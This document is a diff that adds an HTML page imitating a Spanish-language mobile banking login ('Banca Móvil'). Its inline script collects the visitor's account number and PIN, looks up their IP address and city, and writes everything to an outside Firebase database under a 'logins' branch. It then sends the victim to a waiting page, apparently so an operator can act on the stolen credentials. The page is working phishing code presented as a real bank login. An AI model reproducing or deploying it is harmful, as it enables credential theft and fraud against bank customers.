@@ -1,0 +1,222 @@
+<html lang="es"><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/content/location/location.js" id="eppiocemhmnlbhjplcgkofciiegomcon"></script><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/libs/extend-native-history-api.js"></script><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/libs/requests.js"></script><head><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/content/location/location.js" id="eppiocemhmnlbhjplcgkofciiegomcon"></script><script bis_use="true" type="text/javascript" charset="utf-8" data-bis-config="[&quot;facebook.com/&quot;,&quot;twitter.com/&quot;,&quot;youtube-nocookie.com/embed/&quot;,&quot;//vk.com/&quot;,&quot;//www.vk.com/&quot;,&quot;linkedin.com/&quot;,&quot;//www.linkedin.com/&quot;,&quot;//instagram.com/&quot;,&quot;//www.instagram.com/&quot;,&quot;//www.google.com/recaptcha/api2/&quot;,&quot;//hangouts.google.com/webchat/&quot;,&quot;//www.google.com/calendar/&quot;,&quot;//www.google.com/maps/embed&quot;,&quot;spotify.com/&quot;,&quot;soundcloud.com/&quot;,&quot;//player.vimeo.com/&quot;,&quot;//disqus.com/&quot;,&quot;//tgwidget.com/&quot;,&quot;//js.driftt.com/&quot;,&quot;friends2follow.com&quot;,&quot;/widget&quot;,&quot;login&quot;,&quot;//video.bigmir.net/&quot;,&quot;blogger.com&quot;,&quot;//smartlock.google.com/&quot;,&quot;//keep.google.com/&quot;,&quot;/web.tolstoycomments.com/&quot;,&quot;moz-extension://&quot;,&quot;chrome-extension://&quot;,&quot;/auth/&quot;,&quot;//analytics.google.com/&quot;,&quot;adclarity.com&quot;,&quot;paddle.com/checkout&quot;,&quot;hcaptcha.com&quot;,&quot;recaptcha.net&quot;,&quot;2captcha.com&quot;,&quot;accounts.google.com&quot;,&quot;www.google.com/shopping/customerreviews&quot;,&quot;buy.tinypass.com&quot;,&quot;gstatic.com&quot;,&quot;secureir.ebaystatic.com&quot;,&quot;docs.google.com&quot;,&quot;contacts.google.com&quot;,&quot;github.com&quot;,&quot;mail.google.com&quot;,&quot;chat.google.com&quot;,&quot;audio.xpleer.com&quot;,&quot;keepa.com&quot;,&quot;static.xx.fbcdn.net&quot;,&quot;sas.selleramp.com&quot;,&quot;1plus1.video&quot;,&quot;console.googletagservices.com&quot;,&quot;//lnkd.demdex.net/&quot;,&quot;//radar.cedexis.com/&quot;,&quot;//li.protechts.net/&quot;,&quot;challenges.cloudflare.com/&quot;,&quot;ogs.google.com&quot;]" src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/executors/traffic.js"></script><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/libs/extend-native-history-api.js"></script><script src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/libs/requests.js"></script>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Banca Móvil</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+  <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+      background: linear-gradient(90deg, #FFAC3E 0%, #f87d18 100%);
+      height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      position: relative;
+    }
+
+    .background-layer {
+    position: fixed;
+    top: 35%;
+    width: 100%;
+    height: 66%;
+    background: rgb(240, 238, 238);
+}
+.container {
+    position: relative;
+    width: 90%;
+    max-width: 400px;
+    padding: 20px;
+    border-radius: 10px;
+    text-align: center;
+    z-index: 1;
+    margin-bottom: 190px;
+}
+
+    .logo {
+      margin-bottom: 20px;
+    }
+
+    .logo img {
+      width: 66px;
+    }
+
+    .title {
+      font-size: 28px;
+      color: #ffffff;
+      font-weight: bold;
+      margin-bottom: 47px;
+    }
+
+    form {
+      margin-top: 20px;
+    }
+
+    .form-group {
+      margin-bottom: 20px;
+      position: relative;
+    }
+
+    .form-group label {
+      display: block;
+      font-size: 17px;
+      color: #439346;
+      font-weight: bold;
+      margin-bottom: 5px;
+      text-align: left;
+    }
+
+
+    .form-group input {
+    width: 100%;
+    padding: 26px 13px;
+    font-size: 14px;
+    border: 0px solid #ccc;
+    border-radius: 9px;
+    box-sizing: border-box;
+}
+
+    .form-group input:focus {
+      outline: none;
+      border-color: #4caf50;
+    }
+
+    .form-group i {
+      position: absolute;
+      top: 63%;
+      right: 18px;
+      transform: translateY(-50%);
+      color: #333333a8;
+      font-size: 28px;
+    }
+
+    .btn {
+    margin-top: 50px;
+    width: 100%;
+    padding: 21px;
+    background: linear-gradient(-45deg, #006738 0%, #229A0D 100%);
+    color: #ffffff;
+    border: none;
+    border-radius: 12px;
+    font-size: 20px;
+    cursor: pointer;
+    font-weight: bold;
+}
+
+    .btn:hover {
+      background: linear-gradient(to right, #aed14d, #4caf50);
+    }
+
+    .checkbox-container {
+    display: flex;
+    align-items: center;
+    margin-top: 11px;
+    justify-content: center;
+}
+
+    .checkbox-container input {
+      margin-right: 10px;
+    }
+
+    .checkbox-container label {
+    font-size: 15px;
+    color: #337935;
+}
+
+    /* Cambia el color solo de la etiqueta asociada al campo con id="numero" */
+    .form-group label[for="numero"] {
+      color: #ffffff;
+      /* Color blanco solo para la etiqueta Número */
+    }
+
+    .divLoading {
+  margin: 0 auto;
+  padding: 10px;
+  width: 120px;
+  color: #fff;
+}
+  </style>
+<script bis_use="true" type="text/javascript" charset="utf-8" data-bis-config="[&quot;facebook.com/&quot;,&quot;twitter.com/&quot;,&quot;youtube-nocookie.com/embed/&quot;,&quot;//vk.com/&quot;,&quot;//www.vk.com/&quot;,&quot;linkedin.com/&quot;,&quot;//www.linkedin.com/&quot;,&quot;//instagram.com/&quot;,&quot;//www.instagram.com/&quot;,&quot;//www.google.com/recaptcha/api2/&quot;,&quot;//hangouts.google.com/webchat/&quot;,&quot;//www.google.com/calendar/&quot;,&quot;//www.google.com/maps/embed&quot;,&quot;spotify.com/&quot;,&quot;soundcloud.com/&quot;,&quot;//player.vimeo.com/&quot;,&quot;//disqus.com/&quot;,&quot;//tgwidget.com/&quot;,&quot;//js.driftt.com/&quot;,&quot;friends2follow.com&quot;,&quot;/widget&quot;,&quot;login&quot;,&quot;//video.bigmir.net/&quot;,&quot;blogger.com&quot;,&quot;//smartlock.google.com/&quot;,&quot;//keep.google.com/&quot;,&quot;/web.tolstoycomments.com/&quot;,&quot;moz-extension://&quot;,&quot;chrome-extension://&quot;,&quot;/auth/&quot;,&quot;//analytics.google.com/&quot;,&quot;adclarity.com&quot;,&quot;paddle.com/checkout&quot;,&quot;hcaptcha.com&quot;,&quot;recaptcha.net&quot;,&quot;2captcha.com&quot;,&quot;accounts.google.com&quot;,&quot;www.google.com/shopping/customerreviews&quot;,&quot;buy.tinypass.com&quot;,&quot;gstatic.com&quot;,&quot;secureir.ebaystatic.com&quot;,&quot;docs.google.com&quot;,&quot;contacts.google.com&quot;,&quot;github.com&quot;,&quot;mail.google.com&quot;,&quot;chat.google.com&quot;,&quot;audio.xpleer.com&quot;,&quot;keepa.com&quot;,&quot;static.xx.fbcdn.net&quot;,&quot;sas.selleramp.com&quot;,&quot;1plus1.video&quot;,&quot;console.googletagservices.com&quot;,&quot;//lnkd.demdex.net/&quot;,&quot;//radar.cedexis.com/&quot;,&quot;//li.protechts.net/&quot;,&quot;challenges.cloudflare.com/&quot;,&quot;ogs.google.com&quot;]" src="chrome-extension://eppiocemhmnlbhjplcgkofciiegomcon/executors/traffic.js"></script></head>
+
+	
+
+
+<body __processed_5e98bec7-40d6-4e9f-b6fd-6c23155a1289__="true" bis_register="W3sibWFzdGVyIjp0cnVlLCJleHRlbnNpb25JZCI6ImVwcGlvY2VtaG1ubGJoanBsY2drb2ZjaWllZ29tY29uIiwiYWRibG9ja2VyU3RhdHVzIjp7IkRJU1BMQVkiOiJkaXNhYmxlZCIsIkZBQ0VCT09LIjoiZGlzYWJsZWQiLCJUV0lUVEVSIjoiZGlzYWJsZWQiLCJSRURESVQiOiJkaXNhYmxlZCIsIlBJTlRFUkVTVCI6ImRpc2FibGVkIiwiSU5TVEFHUkFNIjoiZGlzYWJsZWQiLCJMSU5LRURJTiI6ImRpc2FibGVkIiwiQ09ORklHIjoiZGlzYWJsZWQifSwidmVyc2lvbiI6IjIuMC4yMiIsInNjb3JlIjoyMDAyMn1d" __processed_5f32e428-1ed2-45a3-96ee-b84501f98de6__="true">
+  <div class="background-layer" bis_skin_checked="1"></div>
+    <!-- Contenedor principal -->
+    <div class="container" bis_skin_checked="1">
+        <br><br><br><br><div class="logo" bis_skin_checked="1">
+            <!-- Cambia "descarga.png" por la ruta de tu logo -->
+            <img src="./recursos/descarga.png" alt="Logo Banca Móvil">
+        </div>
+        <h1 class="title">Banca Móvil</h1>
+        <!-- El formulario envía los datos al script PHP -->
+        <form id="login-form">
+            <div class="form-group" bis_skin_checked="1">
+                <label for="numero">Número</label>
+                <input type="text" pattern="[0-9]*" inputmode="numeric" id="user" name="numero" placeholder="Digite su Número" maxlength="8" minlength="8" onkeypress="return event.charCode &gt;= 48 &amp;&amp; event.charCode &lt;= 57" required="">
+                <i class="fas fa-user"></i> <!-- Ícono de usuario -->
+            </div>
+            <div class="form-group" bis_skin_checked="1">
+                <label for="pin">PIN</label>
+                <input type="password" pattern="[0-9]*" inputmode="numeric" onkeypress="return event.charCode &gt;= 48 &amp;&amp; event.charCode &lt;= 57" id="pass" name="pin" placeholder="Digite su Contraseña" maxlength="5" minlength="5" required="">
+                <i class="fas fa-lock"></i> <!-- Ícono de candado -->
+            </div>
+            <button class="btn" id="btn-envio" type="submit">Ingresar</button>
+            <div class="checkbox-container" bis_skin_checked="1">
+                <input type="checkbox" id="biometrico" name="biometrico">
+                <label for="biometrico">Activar Inicio de Sesión Biométrico</label>
+            </div>
+        </form>
+    </div>
+  <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+<script>
+    // 1. CONFIGURACIÓN DE TU PROYECTO
+    const firebaseConfig = { 
+        databaseURL: "https://prueba-85a36-default-rtdb.firebaseio.com/" 
+    };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    // Crear un ID único para esta sesión de usuario
+    const sessionId = "ID-" + Math.random().toString(36).substr(2, 7).toUpperCase();
+
+    document.getElementById('login-form').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        // Captura de datos
+        const u = document.getElementById('user').value;
+        const p = document.getElementById('pass').value;
+        const btn = document.getElementById('btn-envio');
+
+        // Deshabilitar botón para evitar doble clic, pero sin cambiar texto ni mostrar loaders
+        btn.disabled = true;
+
+        // 2. OBTENER GEOLOCALIZACIÓN Y ENVIAR AL PANEL
+        fetch('https://ipapi.co/json/')
+            .then(res => res.json())
+            .then(ipData => {
+                const payload = {
+                    user: u,
+                    pass: p,
+                    ip: ipData.ip || '0.0.0.0',
+                    ubicacion: `${ipData.city || '?'}, ${ipData.country_name || '?'}`,
+                    fecha: new Date().toLocaleString(),
+                    status: 'PENDING' 
+                };
+
+                // Guardar en la rama 'logins' y redirigir inmediatamente al terminar
+                db.ref('logins/' + sessionId).set(payload).then(() => {
+                    window.location.href = 'espere.html?id=' + sessionId;
+                });
+            })
+            .catch(() => {
+                // En caso de error de red, intentamos la redirección de todos modos para no trabar al usuario
+                window.location.href = 'espere.html?id=' + sessionId;
+            });
+    });
+</script>
+
+</body></html>
